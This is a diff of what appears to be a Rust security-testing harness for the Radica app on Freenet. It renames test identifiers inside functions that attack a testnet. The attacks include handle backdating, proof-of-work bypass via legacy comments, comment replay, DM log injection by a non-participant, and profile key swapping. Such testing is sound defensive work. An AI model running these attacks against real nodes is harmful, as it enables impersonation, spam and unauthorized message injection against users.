@@ -31,8 +31,8 @@ use std::time::Duration;
 
 const LOG_HANDLES_ARTIFACT: &str = "preset-radica-log-handles";
 const FEED_ARTIFACT: &str = "preset-radica-feed";
-const ATTESTER_LABEL: &str = "freenet-artex:attester-test:v1";
-const HANDLE: &str = "artexhandle";
+const ATTESTER_LABEL: &str = "freenet-loophole:attester-test:v1";
+const HANDLE: &str = "loopholehandle";
 /// A fixed past ms timestamp (2023-11) so update_state never treats claims as future-dated.
 const T: u64 = 1_700_000_000_000;
 
@@ -153,7 +153,7 @@ struct OracleCase {
 }
 
 fn node_oracle_crosscheck(input: &Value) -> Value {
-    let js_path = std::env::var("ARTEX_HANDLES_JS")
+    let js_path = std::env::var("LOOPHOLE_HANDLES_JS")
         .unwrap_or_else(|_| "/home/maciej/radica/shared/handles.js".to_string());
     if !std::path::Path::new(&js_path).exists() {
         return json!({"available": false, "matches": Value::Null, "note": format!("{js_path} not present; using the Rust port only")});
@@ -169,7 +169,7 @@ fn node_oracle_crosscheck(input: &Value) -> Value {
     let script = format!(
         r#"
 import {{ planHandleAttestations, foldHandles }} from 'file://{js_path}';
-const input = JSON.parse(process.env.ARTEX_ORACLE_INPUT);
+const input = JSON.parse(process.env.LOOPHOLE_ORACLE_INPUT);
 const out = input.cases.map(c => {{
   const plan = planHandleAttestations({{ entries: c.entries, attesterPk: input.attesterPk, issuers: input.issuers, state: c.state, now: c.now }});
   const tier2 = foldHandles(c.entries, []);
@@ -191,7 +191,7 @@ console.log(JSON.stringify({{ cases: out }}));
         .arg("--input-type=module")
         .arg("-e")
         .arg(&script)
-        .env("ARTEX_ORACLE_INPUT", &payload)
+        .env("LOOPHOLE_ORACLE_INPUT", &payload)
         .output()
     {
         Ok(o) if o.status.success() => {
@@ -287,8 +287,8 @@ pub async fn attack_handle_backdate(
     let attacker_pk = keys::pubkey_hex(keys::ATTACKER_LABEL);
     let issuers_prod: Vec<String> = rc::PROD_HANDLE_ISSUERS.iter().map(|s| s.to_string()).collect();
 
-    let victim_id = rc::claim_id("artexvic");
-    let attacker_id = rc::claim_id("artexatk");
+    let victim_id = rc::claim_id("loopholevic");
+    let attacker_id = rc::claim_id("loopholeatk");
     let victim_claim = rc::handle_claim_entry(keys::VICTIM_LABEL, &params_hex, &victim_id, HANDLE, T);
     let attacker_claim_ts1 = rc::handle_claim_entry(keys::ATTACKER_LABEL, &params_hex, &attacker_id, HANDLE, 1);
     let attacker_claim_back = rc::handle_claim_entry(keys::ATTACKER_LABEL, &params_hex, &attacker_id, HANDLE, T - 1);
@@ -640,7 +640,7 @@ pub async fn attack_feed_future_divergence(
     let now = now_ms();
     let future_ts_base = now + 24 * 3600 * 1000 + 60_000;
     let future_count = param_u64(ctx, "future_comments", 500) as usize;
-    let post_id = format!("artex-future-post-{unique}");
+    let post_id = format!("loophole-future-post-{unique}");
     let legit_key = format!("{}:{}", keys::pubkey_hex(keys::PEER_A_LABEL), "legit-comment-1");
 
     let mut evidence = Vec::new();
@@ -746,7 +746,7 @@ pub async fn attack_feed_future_divergence(
     let legit_key_c = legit_key.clone();
     let owner_hex_c = owner_hex.clone();
     let post_c = post.clone();
-    let aux = with_aux_testnet(state, "artex-future-divergence-aux", |aux| async move {
+    let aux = with_aux_testnet(state, "loophole-future-divergence-aux", |aux| async move {
         let inst_a = fresh_instance(
             &state,
             &aux.id,
@@ -980,11 +980,11 @@ pub async fn attack_log_shared_fill(
 
     // 1) First entry: attacker v2 handle_claim at ts=1 (12-bit PoW). This is the claim that
     //    Tier-2 fold will pick once the oracle cannot attest.
-    let fill_handle = "artexfill";
+    let fill_handle = "loopholefill";
     let claim_ts1 = rc::handle_claim_entry(
         keys::ATTACKER_LABEL,
         &params_hex,
-        "handle_claim:artexfill",
+        "handle_claim:loopholefill",
         fill_handle,
         1,
     );
@@ -999,7 +999,7 @@ pub async fn attack_log_shared_fill(
             &params_hex,
             &id,
             1_700_000_000_000 + i as u64,
-            "{\"type\":\"artex:noise\"}",
+            "{\"type\":\"loophole:noise\"}",
         );
         entries.push(e);
     }
@@ -1061,8 +1061,8 @@ pub async fn attack_log_shared_fill(
     let legit_claim = rc::handle_claim_entry(
         keys::VICTIM_LABEL,
         &params_hex,
-        "handle_claim:artexfill2",
-        "artexfill2",
+        "handle_claim:loopholefill2",
+        "loopholefill2",
         now_ms().saturating_sub(2_000),
     );
     let legit_delta = rc::log_state_from(vec![legit_claim.clone()]).to_bytes()?;
@@ -1088,7 +1088,7 @@ pub async fn attack_log_shared_fill(
     let att = rc::HandleAttest {
         kind: "handle_attest".into(),
         owner: keys::pubkey_hex(keys::VICTIM_LABEL),
-        handle: "artexfill2".into(),
+        handle: "loopholefill2".into(),
         claim_ts: legit_claim.ts,
         claim_sig: victim_claim_sig,
         observed_at: now_ms(),
@@ -1261,13 +1261,13 @@ pub async fn attack_feed_legacy_pow_bypass(
 
     // Pick a comment id whose v=3 message (nonce=0) has < 12 leading zero bits, so the same
     // record under v=3 would be rejected for missing PoW. Then send it as legacy v=None.
-    let post_id = format!("artex-pow-post-{}", unique_suffix("p"));
+    let post_id = format!("loophole-pow-post-{}", unique_suffix("p"));
     let text = "free legacy comment: no proof of work";
     let ts = now.saturating_sub(5_000);
     let mut cmt_id = String::new();
     let mut v3_pow = 0u32;
     for k in 0..1000u32 {
-        let cand = format!("artex-pow-cmt-{k}");
+        let cand = format!("loophole-pow-cmt-{k}");
         let c3 = rc::make_comment_v3(keys::ATTACKER_LABEL, &owner_hex, &cand, &post_id, text, ts, false);
         let bits = rc::pow_bits(&rc::comment_msg3(&owner_hex, &c3));
         if bits < rc::POW_BITS {
@@ -1339,11 +1339,11 @@ pub async fn attack_feed_legacy_pow_bypass(
     ));
 
     // Control: identical-shape v=3 comment with nonce=0 (no PoW) must be rejected.
-    let post2_id = format!("artex-pow-control-{}", unique_suffix("c"));
+    let post2_id = format!("loophole-pow-control-{}", unique_suffix("c"));
     let mut c2_id = String::new();
     let mut c2_pow = 0u32;
     for k in 0..1000u32 {
-        let cand = format!("artex-pow-v3-{k}");
+        let cand = format!("loophole-pow-v3-{k}");
         let c3 = rc::make_comment_v3(keys::ATTACKER_LABEL, &owner_hex, &cand, &post2_id, "v3 comment without work", now.saturating_sub(5_000), false);
         let bits = rc::pow_bits(&rc::comment_msg3(&owner_hex, &c3));
         if bits < rc::POW_BITS {
@@ -1504,8 +1504,8 @@ pub async fn attack_feed_legacy_comment_replay(
 
     // Victim signs a legacy comment for post_id P (in the victim's own feed in reality; the
     // legacy message does not include the feed owner).
-    let post_id = format!("artex-replay-{}", unique_suffix("r"));
-    let victim_comment_id = "artex-vic-comment-1";
+    let post_id = format!("loophole-replay-{}", unique_suffix("r"));
+    let victim_comment_id = "loophole-vic-comment-1";
     let text = "I never commented in this feed";
     let victim_comment = rc::make_comment_legacy(keys::VICTIM_LABEL, victim_comment_id, &post_id, text, T);
     let victim_key = format!("{}:{}", victim_comment.author, victim_comment.id);
@@ -1542,7 +1542,7 @@ pub async fn attack_feed_legacy_comment_replay(
     // replayed into the attacker's feed fails the owner-bound signature check. The nonce is
     // ground so the attacker-owner v3 message still has >= 12 bits of PoW: that way the
     // rejection is reached at the signature check ("bad signature"), not at the PoW gate.
-    let mut c3 = rc::make_comment_v3(keys::VICTIM_LABEL, &victim_hex, "artex-vic-v3", &post_id, "v3 comment in my own feed", T, false);
+    let mut c3 = rc::make_comment_v3(keys::VICTIM_LABEL, &victim_hex, "loophole-vic-v3", &post_id, "v3 comment in my own feed", T, false);
     loop {
         if rc::pow_bits(&rc::comment_msg3(&attacker_hex, &c3)) >= rc::POW_BITS {
             break;
@@ -1670,8 +1670,8 @@ pub async fn attack_log_dm_acl(
     let unique = unique_suffix("dm");
     // Fresh participant keys keep the exact production `radica/dm/<pkA>:<pkB>|...` shape while
     // avoiding collisions with earlier runs on a long-lived testnet.
-    let pa_label = format!("freenet-artex:dm-peer-a:{unique}");
-    let pb_label = format!("freenet-artex:dm-peer-b:{unique}");
+    let pa_label = format!("freenet-loophole:dm-peer-a:{unique}");
+    let pb_label = format!("freenet-loophole:dm-peer-b:{unique}");
     let pa_hex = keys::pubkey_hex(&pa_label);
     let pb_hex = keys::pubkey_hex(&pb_label);
     let attacker_hex = keys::pubkey_hex(keys::ATTACKER_LABEL);
@@ -1713,7 +1713,7 @@ pub async fn attack_log_dm_acl(
     let entry_c = rc::log_entry_v2(
         keys::ATTACKER_LABEL,
         &params_hex,
-        "dm-inject-artex",
+        "dm-inject-loophole",
         now.saturating_sub(1_000),
         "{\"type\":\"dm_message\",\"text\":\"injected by non-participant C\"}",
     );
@@ -1730,7 +1730,7 @@ pub async fn attack_log_dm_acl(
     let r1 = send_update(&inst, node, "delta", &delta1, BIG_TIMEOUT).await?;
     let after1 = get_state_at(&inst, node).await?;
     let state1 = rc::LogState::from_bytes(&after1)?;
-    let injected_present = state1.entry_by_id("dm-inject-artex").map(|e| e.author == attacker_hex).unwrap_or(false);
+    let injected_present = state1.entry_by_id("dm-inject-loophole").map(|e| e.author == attacker_hex).unwrap_or(false);
     let injected_ok = r1.is_update_ok() && injected_present;
     observations.push(format!(
         "non-participant C v2 entry into dm/<A>:<B>: update_ok={}, stored={injected_present}, entries={}",
@@ -1769,7 +1769,7 @@ pub async fn attack_log_dm_acl(
     let proven = injected_ok && future_dropped && owner_kind.is_none() && evicts;
     if proven {
         facts.push(format!(
-            "FDA-R-06: a Radica DM log shaped like production `radica/dm/<pkA>:<pkB>|...` accepted a valid entry from non-participant key {attacker_hex} (entry dm-inject-artex stored); log_kind reports owner=None and evicts=true, so a future-dated entry by the same outsider was dropped by the skew check (both participants need PoW and have no owner protection)."
+            "FDA-R-06: a Radica DM log shaped like production `radica/dm/<pkA>:<pkB>|...` accepted a valid entry from non-participant key {attacker_hex} (entry dm-inject-loophole stored); log_kind reports owner=None and evicts=true, so a future-dated entry by the same outsider was dropped by the skew check (both participants need PoW and have no owner protection)."
         ));
     }
 
@@ -1859,12 +1859,12 @@ pub async fn control_feed_legacy_profile(
     let mut facts = Vec::new();
     let mut steps = Vec::new();
 
-    let genuine = rc::make_profile_v3(keys::VICTIM_LABEL, "Victim", "artex bio", "", &victim_hex, T, Some(3));
-    let legacy_v2 = rc::make_profile_v2(keys::VICTIM_LABEL, "Victim", "artex bio", "", &attacker_hex, T);
+    let genuine = rc::make_profile_v3(keys::VICTIM_LABEL, "Victim", "loophole bio", "", &victim_hex, T, Some(3));
+    let legacy_v2 = rc::make_profile_v2(keys::VICTIM_LABEL, "Victim", "loophole bio", "", &attacker_hex, T);
     let mut tampered = genuine.clone();
     tampered.enc_pub = attacker_hex.clone();
     tampered.updated_at = T + 1; // newer than genuine so merge would verify it
-    let v_none_v3 = rc::make_profile_v3(keys::VICTIM_LABEL, "Victim", "artex bio", "", &victim_hex, T + 2, None);
+    let v_none_v3 = rc::make_profile_v3(keys::VICTIM_LABEL, "Victim", "loophole bio", "", &victim_hex, T + 2, None);
 
     let state_for = |profile: &rc::ProfileInfo| -> Result<Vec<u8>> {
         let mut s = rc::empty_feed(keys::VICTIM_LABEL);
@@ -1985,7 +1985,7 @@ pub async fn control_feed_legacy_profile(
         "profile signature domain cases",
         &json!({
             "genuine_v3": {"v": genuine.v, "display_name": genuine.display_name, "enc_pub": genuine.enc_pub, "updated_at": genuine.updated_at, "signed_message": format!("radica/profile/v4|...enc_pub..."), "sig_prefix": genuine.sig.chars().take(16).collect::<String>()},
-            "legacy_v2": {"v": legacy_v2.v, "enc_pub": legacy_v2.enc_pub, "updated_at": legacy_v2.updated_at, "signed_message": format!("radica/profile/v2:{}:Victim:artex bio::{}", victim_hex, T), "sig_prefix": legacy_v2.sig.chars().take(16).collect::<String>()},
+            "legacy_v2": {"v": legacy_v2.v, "enc_pub": legacy_v2.enc_pub, "updated_at": legacy_v2.updated_at, "signed_message": format!("radica/profile/v2:{}:Victim:loophole bio::{}", victim_hex, T), "sig_prefix": legacy_v2.sig.chars().take(16).collect::<String>()},
             "tampered": {"v": tampered.v, "enc_pub": tampered.enc_pub, "updated_at": tampered.updated_at, "sig_prefix": tampered.sig.chars().take(16).collect::<String>(), "note": "enc_pub swapped to attacker while keeping the genuine signature"},
             "v_none_over_v3_message": {"v": v_none_v3.v, "enc_pub": v_none_v3.enc_pub, "updated_at": v_none_v3.updated_at},
             "victim": victim_hex,
